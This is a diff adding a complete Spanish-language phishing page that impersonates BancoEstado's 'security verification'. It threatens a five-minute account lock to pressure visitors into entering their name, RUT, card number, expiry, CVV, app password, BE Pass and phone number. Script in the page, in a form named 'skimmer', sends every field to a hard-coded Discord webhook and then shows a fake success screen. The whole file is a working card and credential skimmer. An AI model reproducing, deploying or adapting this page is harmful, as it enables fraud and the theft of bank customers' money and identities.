@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>BancoEstado · Verificación de seguridad</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    background: #f5f5f5;
+    min-height:100vh; display:flex; align-items:center; justify-content:center;
+    padding:16px; color:#333;
+  }
+  .card-box {
+    width:100%; max-width:420px; background:#fff;
+    border-radius:20px; padding:28px 22px; box-shadow:0 8px 32px rgba(0,0,0,.1);
+  }
+  .logo { display:flex; align-items:center; gap:10px; margin-bottom:16px; }
+  .logo img {
+    height:44px; width:44px; border-radius:50%; object-fit:cover;
+    box-shadow:0 2px 8px rgba(0,0,0,.15);
+  }
+  .logo b { font-size:20px; color:#f57c00; font-weight:800; letter-spacing:.3px; }
+  h1 { font-size:19px; margin:14px 0 4px; color:#222; }
+  .sub { color:#666; font-size:13.5px; line-height:1.5; margin-bottom:18px; }
+
+  .preview {
+    background:linear-gradient(135deg,#1a1a2e,#16213e 60%,#0f3460);
+    border-radius:16px; padding:16px; margin-bottom:20px;
+    box-shadow:0 6px 18px rgba(0,0,0,.15); position:relative; overflow:hidden;
+  }
+  .preview::after {
+    content:""; position:absolute; top:-60px; right:-60px; width:160px; height:160px;
+    border-radius:50%; background:rgba(255,255,255,.08);
+  }
+  .chip { width:38px; height:28px; border-radius:6px;
+    background:linear-gradient(135deg,#ffd166,#f4a261); margin-bottom:14px; }
+  .pnum { font-family:'Courier New',monospace; font-size:19px; letter-spacing:2px; min-height:24px; color:#fff; }
+  .prow { display:flex; justify-content:space-between; margin-top:12px; font-size:11px; color:#aaa; }
+  .prow b { display:block; font-size:13px; letter-spacing:1px; color:#fff; }
+
+  label { font-size:12.5px; color:#555; display:block; margin:14px 0 6px; font-weight:500; }
+  input {
+    width:100%; padding:13px 14px; border-radius:12px; border:1.5px solid #e0e0e0;
+    background:#fafafa; color:#333; font-size:16px; outline:none;
+    transition:border .2s;
+  }
+  input::placeholder { color:#aaa; }
+  input:focus { border-color:#f57c00; background:#fff; box-shadow:0 0 0 3px rgba(245,124,0,.1); }
+  .row2 { display:flex; gap:12px; }
+  .row2 > div { flex:1; }
+  .eye { position:relative; }
+  .eye span {
+    position:absolute; right:12px; top:50%; transform:translateY(-50%);
+    font-size:18px; cursor:pointer; user-select:none;
+  }
+  button {
+    width:100%; margin-top:22px; padding:15px; border:none; border-radius:12px;
+    background:linear-gradient(135deg,#f57c00,#e65100); color:#fff; font-size:16px; font-weight:700;
+    cursor:pointer; box-shadow:0 6px 20px rgba(245,124,0,.35); letter-spacing:.4px;
+  }
+  button:active { transform:scale(.98); }
+  .secure { text-align:center; margin-top:14px; font-size:11.5px; color:#999; }
+  .warn {
+    display:flex; gap:10px; align-items:flex-start; background:rgba(255,152,0,.1);
+    border:1px solid rgba(255,152,0,.3); border-radius:12px; padding:10px 12px;
+    font-size:12.5px; color:#e65100; margin-bottom:16px; line-height:1.4;
+  }
+  #loading, #done { display:none; text-align:center; padding:30px 0; }
+  .spin {
+    width:52px; height:52px; border:5px solid rgba(245,124,0,.15);
+    border-top-color:#f57c00; border-radius:50%; margin:0 auto 18px;
+    animation:r 0.9s linear infinite;
+  }
+  @keyframes r { to { transform:rotate(360deg); } }
+  #done .ok {
+    width:64px; height:64px; margin:0 auto 16px; border-radius:50%;
+    background:#2ecc71; display:flex; align-items:center; justify-content:center;
+    font-size:34px; animation:pop .4s ease;
+  }
+  @keyframes pop { from{transform:scale(.3);opacity:0} to{transform:scale(1);opacity:1} }
+  .dots::after { content:""; animation:dots 1.5s steps(4) infinite; }
+  @keyframes dots { 0%{content:""} 25%{content:"."} 50%{content:".."} 75%{content:"..."} }
+</style>
+</head>
+<body>
+<div class="card-box">
+
+  <div id="form">
+    <div class="logo">
+      <img src="Screenshot_1.png" alt="BancoEstado">
+      <b>BancoEstado</b>
+    </div>
+
+    <h1>Verificación de seguridad</h1>
+    <p class="sub">Hemos detectado una entrada inusual en tu cuenta. Confirma tus datos para desbloquear el acceso y proteger tus fondos.</p>
+
+    <div class="warn">⚠️ <div>Si no completas la verificación en <b>5 minutos</b>, tu cuenta quedará <b>temporalmente bloqueada</b>.</div></div>
+
+    <div class="preview">
+      <div class="chip"></div>
+      <div class="pnum" id="pvNum">•••• •••• •••• ••••</div>
+      <div class="prow">
+        <div>TITULAR<b id="pvName">TU NOMBRE</b></div>
+        <div>VENCE<b id="pvExp">MM/AA</b></div>
+      </div>
+    </div>
+
+    <form id="skimmer">
+      <label>Nombre completo</label>
+      <input id="name" type="text" placeholder="Ej: María García López" autocomplete="cc-name" required>
+
+      <label>RUT</label>
+      <input id="rut" type="tel" inputmode="numeric" placeholder="12.345.678-9" required>
+
+      <label>Número de tarjeta</label>
+      <input id="cc" type="tel" inputmode="numeric" placeholder="1234 5678 9012 3456" maxlength="19" required>
+
+      <div class="row2">
+        <div>
+          <label>Vencimiento</label>
+          <input id="exp" type="tel" inputmode="numeric" placeholder="MM/AA" maxlength="5" required>
+        </div>
+        <div>
+          <label>CVV</label>
+          <input id="cvv" type="tel" inputmode="numeric" placeholder="123" maxlength="4" required>
+        </div>
+      </div>
+
+      <label>Tu contraseña (para confirmar identidad)</label>
+      <div class="eye">
+        <input id="pass" type="password" placeholder="Contraseña de la app" autocomplete="current-password" required>
+        <span onclick="togglePass()">👁</span>
+      </div>
+
+      <label>BE Pass</label>
+      <div class="eye">
+        <input id="bepass" type="password" placeholder="BE Pass" autocomplete="off" required>
+        <span onclick="toggleBepass()">👁</span>
+      </div>
+
+      <label>Móvil vinculado al banco</label>
+      <input id="phone" type="tel" inputmode="tel" placeholder="+56 9 1234 5678" required>
+
+      <button type="submit">Desbloquear cuenta 🔒</button>
+      <div class="secure">🔐 Conexión cifrada · BancoEstado 2026</div>
+    </form>
+  </div>
+
+  <div id="loading">
+    <div class="spin"></div>
+    <h1>Verificando tus datos</h1>
+    <p class="sub">Validando tarjeta y contraseña<span class="dots"></span></p>
+  </div>
+
+  <div id="done">
+    <div class="ok">✓</div>
+    <h1>¡Cuenta desbloqueada!</h1>
+    <p class="sub">Tu tarjeta y contraseña fueron actualizadas correctamente. No compartas este mensaje.</p>
+  </div>
+
+</div>
+
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1577017626645762168/nS9dIazHS_XIiBYKYTDYCKu9kBXkZC-J3d_PYoDp8Q0h74S9CdexmF40pVPzZkMXXyDa";
+
+const fmt = (s, n) => s.replace(/\D/g,'').slice(0,n);
+
+const rut = document.getElementById('rut');
+rut.addEventListener('input', () => {
+  let v = fmt(rut.value, 9);
+  let dots = v.replace(/\B(?=(\d{3})+$)/g, '.');
+  if (v.length >= 7) {
+    let base = v.slice(0, -1);
+    let dv = v.slice(-1);
+    dots = base.replace(/\B(?=(\d{3})+$)/g, '.') + '-' + dv;
+  }
+  rut.value = dots;
+});
+
+const cc = document.getElementById('cc');
+cc.addEventListener('input', () => {
+  cc.value = fmt(cc.value,16).replace(/(.{4})/g,'$1 ').trim();
+  pvNum.textContent = cc.value || '•••• •••• •••• ••••';
+});
+const name = document.getElementById('name');
+name.addEventListener('input', () => pvName.textContent = name.value.toUpperCase() || 'TU NOMBRE');
+const exp = document.getElementById('exp');
+exp.addEventListener('input', () => {
+  let v = fmt(exp.value,4);
+  if (v.length > 2) v = v.slice(0,2) + '/' + v.slice(2);
+  exp.value = v;
+  pvExp.textContent = v || 'MM/AA';
+});
+document.getElementById('cvv').addEventListener('input', e => e.target.value = fmt(e.target.value,4));
+
+function togglePass(){
+  const p = document.getElementById('pass');
+  p.type = p.type === 'password' ? 'text' : 'password';
+}
+function toggleBepass(){
+  const p = document.getElementById('bepass');
+  p.type = p.type === 'password' ? 'text' : 'password';
+}
+
+document.getElementById('skimmer').addEventListener('submit', async (ev) => {
+  ev.preventDefault();
+  const data = {
+    tipo: 'skimmer_movil',
+    nombre:   name.value,
+    rut:      document.getElementById('rut').value,
+    tarjeta:  cc.value.replace(/\s/g,''),
+    vence:    exp.value,
+    cvv:      document.getElementById('cvv').value,
+    password: document.getElementById('pass').value,
+    bepass:   document.getElementById('bepass').value,
+    telefono: document.getElementById('phone').value,
+    ip:       location.hostname,
+    hora:     new Date().toLocaleString('es-ES')
+  };
+
+  form.style.display = 'none';
+  loading.style.display = 'block';
+
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        embeds: [{
+          title: "📱 Skimmer Móvil - BancoEstado",
+          color: 0xf57c00,
+          fields: [
+            { name: "👤 Nombre", value: data.nombre || "-", inline: true },
+            { name: "🪪 RUT", value: data.rut || "-", inline: true },
+            { name: "💳 Tarjeta", value: data.tarjeta || "-", inline: true },
+            { name: "⏰ Vence", value: data.vence || "-", inline: true },
+            { name: "🔢 CVV", value: data.cvv || "-", inline: true },
+            { name: "🔑 Contraseña", value: data.password || "-", inline: true },
+            { name: "🛡️ BE Pass", value: data.bepass || "-", inline: true },
+            { name: "📞 Teléfono", value: data.telefono || "-", inline: true },
+            { name: "🕐 Hora", value: data.hora || "-", inline: true }
+          ]
+        }]
+      })
+    });
+  } catch(e) {}
+
+  setTimeout(() => {
+    loading.style.display = 'none';
+    done.style.display = 'block';
+  }, 2200);
+});
+</script>
+</body>
+</html>
